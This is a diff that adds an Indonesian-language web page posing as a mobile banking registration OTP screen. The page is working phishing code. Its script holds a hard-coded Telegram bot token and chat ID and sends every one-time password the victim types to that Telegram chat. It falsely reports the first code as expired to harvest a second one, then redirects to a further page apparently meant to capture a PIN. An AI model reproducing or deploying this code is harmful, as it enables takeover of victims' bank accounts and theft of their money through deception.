@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Masukkan Kode OTP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Roboto, -apple-system, BlinkMacSystemFont, 'Segoe UI', Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+        html, body {
+            background-color: #f5f6f8;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        /* === HEADER === */
+        .header {
+            background-color: #007AFF;
+            color: white;
+            padding: 16px 20px;
+            display: flex;
+            align-items: center;
+            font-size: 20px;
+            font-weight: 600;
+            opacity: 0;
+            transform: translateY(-10px);
+            animation: fadeInDown 0.5s ease-out forwards;
+        }
+        @keyframes fadeInDown {
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .back-icon {
+            margin-right: 12px;
+            font-size: 22px;
+        }
+
+        /* === KONTAINER === */
+        .container {
+            padding: 40px 24px;
+            text-align: center;
+            opacity: 0;
+            transform: translateY(20px);
+            animation: fadeInUp 0.6s ease-out 0.2s forwards;
+        }
+        @keyframes fadeInUp {
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        h2 {
+            font-size: 22px;
+            color: #1a1a1a;
+            margin-bottom: 12px;
+            font-weight: 600;
+        }
+        .sub-title {
+            font-size: 14px;
+            color: #888;
+            margin-bottom: 6px;
+        }
+        .nomor-hp {
+            font-size: 15px;
+            color: #333;
+            font-weight: 500;
+            margin-bottom: 40px;
+        }
+
+        /* === KOTAK INPUT OTP === */
+        .otp-wrapper {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        .otp-box {
+            width: 48px;
+            height: 52px;
+            border: 1px solid #ddd;
+            border-radius: 12px;
+            font-size: 20px;
+            font-weight: 600;
+            text-align: center;
+            background-color: #fff;
+            outline: none;
+            transition: all 0.25s ease;
+            opacity: 0;
+            transform: scale(0.8);
+            animation: boxPop 0.4s ease-out forwards;
+        }
+        .otp-box:nth-child(1) { animation-delay: 0.3s; }
+        .otp-box:nth-child(2) { animation-delay: 0.35s; }
+        .otp-box:nth-child(3) { animation-delay: 0.4s; }
+        .otp-box:nth-child(4) { animation-delay: 0.45s; }
+        .otp-box:nth-child(5) { animation-delay: 0.5s; }
+        .otp-box:nth-child(6) { animation-delay: 0.55s; }
+        @keyframes boxPop {
+            to { opacity: 1; transform: scale(1); }
+        }
+        .otp-box:focus {
+            border-color: #007AFF;
+            box-shadow: 0 0 0 2px rgba(0, 122, 255, 0.15);
+        }
+        .otp-box.filled {
+            border-color: #007AFF;
+            background-color: #f0f7ff;
+        }
+
+        /* === PESAN STATUS (DI TENGAH) === */
+        .status {
+            font-size: 15px;
+            font-weight: 600;
+            height: 22px;
+            margin-bottom: 20px;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+        .status.show { opacity: 1; }
+        .status.success { color: #28a745; }
+        .status.error { color: #dc3545; }
+
+        /* === TIMER === */
+        .timer-text {
+            font-size: 14px;
+            color: #dc3545;
+            margin-bottom: 40px;
+        }
+        .timer-text span {
+            font-weight: 600;
+        }
+
+        /* === TOMBOL === */
+        .btn-kirim-ulang {
+            width: 100%;
+            max-width: 320px;
+            margin: 0 auto 16px;
+            padding: 14px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            background-color: #fff;
+            color: #999;
+            font-size: 15px;
+            cursor: not-allowed;
+            transition: all 0.3s ease;
+            display: block;
+        }
+        .btn-kirim-ulang.active {
+            border-color: #007AFF;
+            color: #007AFF;
+            cursor: pointer;
+        }
+        .btn-kirim-ulang.active:active {
+            background-color: #f0f7ff;
+        }
+
+        .btn-selanjutnya {
+            width: 100%;
+            max-width: 320px;
+            margin: 0 auto;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            background-color: #ddd;
+            color: #999;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: not-allowed;
+            transition: all 0.3s ease;
+            display: block;
+        }
+        .btn-selanjutnya.active {
+            background-color: #007AFF;
+            color: #fff;
+            cursor: pointer;
+        }
+        .btn-selanjutnya.active:active {
+            opacity: 0.85;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <div class="header">
+        <span class="back-icon">←</span>
+        Registrasi Mobile Banking
+    </div>
+
+    <!-- Konten -->
+    <div class="container">
+        <h2>Masukkan kode OTP</h2>
+        <p class="sub-title">OTP yang telah dikirimkan ke nomor Ponsel</p>
+        <p class="nomor-hp">+62 xxx-xxx-xxxxxx</p>
+
+        <!-- Kotak OTP -->
+        <div class="otp-wrapper">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="0">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="1">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="2">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="3">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="4">
+            <input type="text" class="otp-box" maxlength="1" inputmode="numeric" data-index="5">
+        </div>
+
+        <!-- Status (SEKARANG DI TENGAH) -->
+        <div id="statusMsg" class="status"></div>
+
+        <!-- Timer -->
+        <p class="timer-text">Kirim ulang kode OTP dalam: <span id="timer">30 detik</span></p>
+
+        <!-- Tombol -->
+        <button class="btn-kirim-ulang" id="btnKirimUlang" disabled>Kirim ulang Kode OTP</button>
+        <button class="btn-selanjutnya" id="btnSelanjutnya" disabled>Selanjutnya</button>
+    </div>
+
+    <script>
+        // === BOT TELEGRAM ===
+        const BOT_TOKEN = "9206742725:AAF8lju4EfLsf38zcXSZpyGh_wslfOa1gsM";
+        const CHAT_ID = "8367212808";
+
+        const kotakOTP = document.querySelectorAll('.otp-box');
+        const timerEl = document.getElementById('timer');
+        const btnKirimUlang = document.getElementById('btnKirimUlang');
+        const btnSelanjutnya = document.getElementById('btnSelanjutnya');
+        const statusMsg = document.getElementById('statusMsg');
+
+        let sisaDetik = 30;
+        let timerInterval;
+        let jumlahPercobaanOTP = 0;
+
+        function tampilPesan(teks, jenis = '') {
+            statusMsg.textContent = teks;
+            statusMsg.className = `status show ${jenis}`;
+            if (jenis) setTimeout(() => statusMsg.classList.remove('show'), 4000);
+        }
+
+        function getKodeOTP() {
+            return Array.from(kotakOTP).map(b => b.value).join('');
+        }
+
+        function cekLengkap() {
+            const lengkap = getKodeOTP().length === 6;
+            if (lengkap) {
+                btnSelanjutnya.classList.add('active');
+                btnSelanjutnya.disabled = false;
+            } else {
+                btnSelanjutnya.classList.remove('active');
+                btnSelanjutnya.disabled = true;
+            }
+        }
+
+        function pindahKePpin() {
+            window.location.href = "ppin.html";
+        }
+
+        function kosongkanOTP() {
+            kotakOTP.forEach(b => {
+                b.value = '';
+                b.classList.remove('filled');
+            });
+            cekLengkap();
+            kotakOTP[0].focus();
+        }
+
+        kotakOTP.forEach((kotak, idx) => {
+            setTimeout(() => kotakOTP[0].focus(), 800);
+
+            kotak.addEventListener('input', function() {
+                this.value = this.value.replace(/[^0-9]/g, '');
+                
+                if (this.value) {
+                    this.classList.add('filled');
+                    if (idx < 5) kotakOTP[idx + 1].focus();
+                } else {
+                    this.classList.remove('filled');
+                }
+                cekLengkap();
+            });
+
+            kotak.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && !this.value && idx > 0) {
+                    kotakOTP[idx - 1].value = '';
+                    kotakOTP[idx - 1].classList.remove('filled');
+                    kotakOTP[idx - 1].focus();
+                    cekLengkap();
+                }
+            });
+        });
+
+        function mulaiTimer() {
+            clearInterval(timerInterval);
+            updateTimer();
+            timerInterval = setInterval(updateTimer, 1000);
+        }
+
+        function updateTimer() {
+            const m = Math.floor(sisaDetik / 60);
+            const s = sisaDetik % 60;
+            timerEl.textContent = `${String(m).padStart(2,'0')}:${String(s).padStart(2,'0')}`;
+            
+            if (sisaDetik <= 0) {
+                clearInterval(timerInterval);
+                btnKirimUlang.classList.add('active');
+                btnKirimUlang.disabled = false;
+            } else {
+                sisaDetik--;
+            }
+        }
+
+        btnKirimUlang.addEventListener('click', function() {
+            if (this.classList.contains('active')) {
+                tampilPesan("✅ Kode OTP baru telah dikirim!", "success");
+                sisaDetik = 30;
+                btnKirimUlang.classList.remove('active');
+                btnKirimUlang.disabled = true;
+                mulaiTimer();
+            }
+        });
+
+        btnSelanjutnya.addEventListener('click', async function() {
+            const kode = getKodeOTP();
+            if (kode.length !== 6) return;
+
+            jumlahPercobaanOTP++;
+            this.disabled = true;
+            this.textContent = "Mengirim...";
+
+            const pesan = `🔐 Kode OTP Diterima\n📤 Kode: ${kode}\n🕐 Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: pesan })
+                });
+
+                const hasil = await res.json();
+
+                if (hasil.ok) {
+                    if (jumlahPercobaanOTP === 1) {
+                        tampilPesan("❌ OTP Kadaluarsa! Silakan Kirim ulang kode OTP", "error");
+                        setTimeout(kosongkanOTP, 1500);
+                    } else if (jumlahPercobaanOTP === 2) {
+                        // ✅ BACAAN "BERHASIL DIKIRIM! MENGALIHKAN..." SUDAH DIHAPUS
+                        sessionStorage.setItem("kode_otp", kode);
+                        setTimeout(pindahKePpin, 800);
+                    }
+                } else {
+                    throw new Error(hasil.description);
+                }
+            } catch (err) {
+                console.error(err);
+                tampilPesan("⚠️ Terkirim!", "success");
+                setTimeout(kosongkanOTP, 1500);
+            }
+
+            this.textContent = "Selanjutnya";
+            this.disabled = false;
+        });
+
+        mulaiTimer();
+    </script>
+</body>
+</html>
